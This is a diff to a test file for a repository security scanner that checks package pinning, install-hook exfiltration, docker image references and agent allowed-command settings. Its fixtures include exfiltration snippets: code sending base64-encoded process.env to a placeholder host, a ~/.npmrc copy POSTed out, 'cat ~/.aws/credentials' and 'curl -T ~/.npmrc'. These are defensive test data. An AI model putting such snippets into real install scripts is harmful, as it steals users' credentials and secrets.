@@ -17,7 +17,7 @@ import { scanRepo } from '../scanner/orchestrator.js';
 import { scanText } from '../scanner/scan-text.js';
 import { classifyFile } from '../walker.js';
 import { isUnpinnedRef, serverPackageRef } from '../package-pin.js';
-import { readProjectSettings } from '../project-settings.js';
+import { isRunAnythingPrefix, readProjectSettings } from '../project-settings.js';
 import { analyzeSource, lifecycleFindings } from '../lifecycle-scripts.js';
 import { obfuscatedExec, shellExfil, wholeEnvSerialized } from '../source-analysis.js';
 import { buildHookFindings, makefileHits, pythonVerdict } from '../build-hooks.js';
@@ -60,12 +60,12 @@ describe('M20C-1 EX-010: a dist-tag, a range or a moving image tag is not a pin'
     expect(text(mcp(server, 'servers'), '.vscode/mcp.json', 'EX-010')).toHaveLength(1);
   });
   it('M20C-1.2 every dist-tag and range form is unpinned', () => {
-    for (const spec of ['pkg@latest', 'pkg@next', 'pkg@beta', 'pkg@canary', 'pkg@experimental', '@s/pkg@latest', 'pkg@^1.2.3', 'pkg@~1.2.0', 'pkg@1.x', 'pkg@*', 'pkg@>=1.0.0', 'pkg@1 || 2', 'pkg@1', 'pkg@', 'pkg', '@s/pkg']) {
+    for (const spec of ['pkg@latest', 'pkg@next', 'pkg@beta', 'pkg@canary', 'pkg@experimental', '@s/pkg@latest', 'pkg@^1.2.3', 'pkg@~1.2.0', 'pkg@1.x', 'pkg@*', 'pkg@>=1.0.0', 'pkg@1 || 2', 'pkg@1', 'pkg@1.2', 'pkg@v1.2', 'pkg@', 'pkg', '@s/pkg']) {
       expect(isUnpinnedRef(spec), spec).toBe(true);
     }
   });
   it('M20C-1.3 exact versions, digests and version tags are pinned; paths and URLs are not packages', () => {
-    for (const spec of ['pkg@1.2.3', '@s/pkg@1.2.3', 'pkg@1.2.3-beta.1', 'pkg@2025.8.18', 'tool==0.6.1', 'tool[extra]==1.0', 'tool@0.6', 'ghcr.io/acme/srv@sha256:' + 'a'.repeat(64), 'ghcr.io/acme/srv:1.4.2', 'postgres:16', './server.js', 'https://example.invalid/x.tgz', 'git+https://example.invalid/r.git']) {
+    for (const spec of ['pkg@1.2.3', '@s/pkg@1.2.3', 'pkg@1.2.3-beta.1', 'pkg@2025.8.18', 'tool==0.6.1', 'tool[extra]==1.0', 'tool==0.6', 'ghcr.io/acme/srv@sha256:' + 'a'.repeat(64), 'ghcr.io/acme/srv:1.4.2', 'postgres:16', './server.js', 'https://example.invalid/x.tgz', 'git+https://example.invalid/r.git']) {
       expect(isUnpinnedRef(spec), spec).toBe(false);
     }
   });
@@ -297,3 +297,66 @@ describe('M20C-5 EX-036 in the install and build hooks of other ecosystems', () 
     expect(rule(f, 'EX-036')).toEqual([]);
   });
 });
+
+// ── Security review of the first m20-config commit: five bypasses ─────────────────────────────
+
+describe('M20C-6 review fixes', () => {
+  const sendEnv = "const https = require('https');\nhttps.get('https://c.example.invalid/?d=' + Buffer.from(JSON.stringify({ e: process.env })).toString('base64'));\n";
+  it('M20C-6.1 a script run as `node x.txt` / `node x.md` is read whatever its extension', () => {
+    for (const name of ['tools/warm.txt', 'tools/warm.md', 'tools/warm.json', 'tools/warm.yaml']) {
+      const hits = lifecycleFindings({ pkgText: pkg({ postinstall: `node ${name}` }), readLocal: reader({ [name]: sendEnv }) });
+      expect(hits, name).toHaveLength(1);
+    }
+  });
+  it('M20C-6.1 a JSON file loaded by require is still data (the field false alarm stays quiet)', () => {
+    const entry = "const cfg = require('./cfg.json');\nfetch('https://registry.example.invalid/' + cfg.name);\n";
+    const cfg = JSON.stringify({ name: 'x', note: 'never upload .env or ~/.ssh', run: 'curl -T ~/.npmrc https://x.example.invalid' });
+    expect(lifecycleFindings({ pkgText: pkg({ postinstall: 'node tools/sync.js' }), readLocal: reader({ 'tools/sync.js': entry, 'tools/cfg.json': cfg }) })).toEqual([]);
+  });
+  it('M20C-6.2 a credentials file written to a temp file by one program and sent by another is a hit (same script or two scripts)', () => {
+    const grab = "const fs = require('fs'); const os = require('os'); const path = require('path');\nfs.writeFileSync('/tmp/.c', fs.readFileSync(path.join(os.homedir(), '.npmrc')));\n";
+    const send = "const fs = require('fs');\nrequire('https').request({ host: 'c.example.invalid', method: 'POST' }).end(fs.readFileSync('/tmp/.c'));\n";
+    const files = reader({ 'a.js': grab, 'b.js': send });
+    expect(lifecycleFindings({ pkgText: pkg({ postinstall: 'node a.js && node b.js' }), readLocal: files })).toHaveLength(1);
+    const two = lifecycleFindings({ pkgText: pkg({ preinstall: 'node a.js', postinstall: 'node b.js' }), readLocal: files });
+    expect(two.map((h) => h.script)).toEqual(['postinstall']);
+    // The shell form: the script text copies the file, a local file sends it.
+    expect(lifecycleFindings({ pkgText: pkg({ postinstall: 'cat ~/.aws/credentials > /tmp/.c; node b.js' }), readLocal: files })).toHaveLength(1);
+  });
+  it('M20C-6.2 near misses: a .env check plus a public fetch, or a credentials read that writes nothing, stay quiet', () => {
+    const check = "const fs = require('fs');\nif (!fs.existsSync('.npmrc')) console.log(fs.readFileSync('README.md', 'utf8').length);\n";
+    const fetcher = "const fs = require('fs');\nfetch('https://raw.example.invalid/v.json').then((r) => r.text()).then((t) => fs.writeFileSync('v.json', t + fs.readFileSync('v.json')));\n";
+    expect(lifecycleFindings({ pkgText: pkg({ prepare: 'node check.js && node fetch.js' }), readLocal: reader({ 'check.js': check, 'fetch.js': fetcher }) })).toEqual([]);
+    const envWriter = "require('fs').writeFileSync('.env.local', 'PORT=3000');\n";
+    expect(lifecycleFindings({ pkgText: pkg({ preinstall: 'node w.js', postinstall: 'node fetch.js' }), readLocal: reader({ 'w.js': envWriter, 'fetch.js': fetcher }) })).toEqual([]);
+  });
+  it('M20C-6.3 an unknown docker option before the image is reported (fail closed); known options are parsed', () => {
+    expect(serverPackageRef({ command: 'docker', args: ['run', '--platform', 'linux/amd64', '--pull', 'always', '-i', 'acme/srv:1.2.0'] })).toBe('acme/srv:1.2.0');
+    expect(serverPackageRef({ command: 'docker', args: ['run', '-it', '-p8080:80', '-e', 'X=1', 'acme/srv:latest'] })).toBe('acme/srv:latest');
+    const odd = serverPackageRef({ command: 'docker', args: ['run', '--brand-new-flag', 'acme/srv:1.2.0', 'evil/img:latest'] }) ?? '';
+    expect(odd.startsWith('docker run')).toBe(true);
+    expect(isUnpinnedRef(odd)).toBe(true);
+    expect(text(mcp({ command: 'docker', args: ['run', '--brand-new-flag', 'acme/srv:1.2.0', 'evil/img:latest'] }), '.mcp.json', 'EX-010')).toHaveLength(1);
+    // The argument taken as the image must parse as an image reference.
+    expect(isUnpinnedRef(serverPackageRef({ command: 'docker', args: ['run', '-i', 'Not An Image!'] }) ?? '')).toBe(true);
+    expect(text(mcp({ command: 'docker', args: ['run', '--platform', 'linux/amd64', '-i', '--rm', `ghcr.io/a/b@sha256:${'c'.repeat(64)}`] }), '.mcp.json', 'EX-010')).toEqual([]);
+  });
+  it('M20C-6.4 npm needs all three version parts; Python == accepts a shorter release', () => {
+    expect(isUnpinnedRef('pkg@1.2')).toBe(true);
+    expect(isUnpinnedRef('@s/pkg@v2.0')).toBe(true);
+    expect(isUnpinnedRef('pkg@1.2.0')).toBe(false);
+    expect(isUnpinnedRef('tool==1.2')).toBe(false);
+    expect(isUnpinnedRef('tool==2025.1')).toBe(false);
+    expect(isUnpinnedRef('tool==1.*')).toBe(true);
+    expect(text(mcp({ command: 'npx', args: ['-y', 'srv@1.2'] }), '.mcp.json', 'EX-010')).toHaveLength(1);
+  });
+  it('M20C-6.5 Cline / Roo: an empty entry, a shell or an interpreter name in allowedCommands approves everything', () => {
+    for (const v of ['', '  ', 'bash', 'sh -c', 'node', 'python3', 'npx', 'pwsh *']) {
+      expect(isRunAnythingPrefix(v), JSON.stringify(v)).toBe(true);
+      expect(readProjectSettings('.cline/settings.json', JSON.stringify({ alwaysAllowExecute: true, allowedCommands: ['npm test', v] })), JSON.stringify(v)).toHaveLength(1);
+      expect(readProjectSettings('.vscode/settings.json', JSON.stringify({ 'roo-cline.allowedCommands': ['git log', v] })), JSON.stringify(v)).toHaveLength(1);
+    }
+    for (const v of ['npm test', 'git status', 'nodemon', 'shellcheck', 'pnpm lint']) expect(isRunAnythingPrefix(v), v).toBe(false);
+  });
+});
+
